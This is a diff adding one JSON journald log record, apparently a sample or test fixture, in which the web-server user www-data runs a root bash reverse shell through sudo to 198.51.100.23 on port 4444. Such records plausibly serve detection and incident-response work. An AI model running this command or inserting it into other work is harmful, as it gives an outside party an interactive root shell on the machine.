@@ -1,0 +1,13 @@
+{
+  "timestamp": "2026-12-19T02:47:55Z",
+  "event_id": "journal:1a2d44f08b7c3e519d62a0c7",
+  "source": "journald",
+  "host": "vps",
+  "identifier": "sudo",
+  "unit": "apache2.service",
+  "pid": 60311,
+  "message": "sudo[60311]: www-data : TTY=unknown ; PWD=/var/www ; USER=root ; COMMAND=/usr/bin/bash -c bash -i >& /dev/tcp/198.51.100.23/4444 0>&1",
+  "uid": 0,
+  "comm": "sudo",
+  "transport": "syslog"
+}
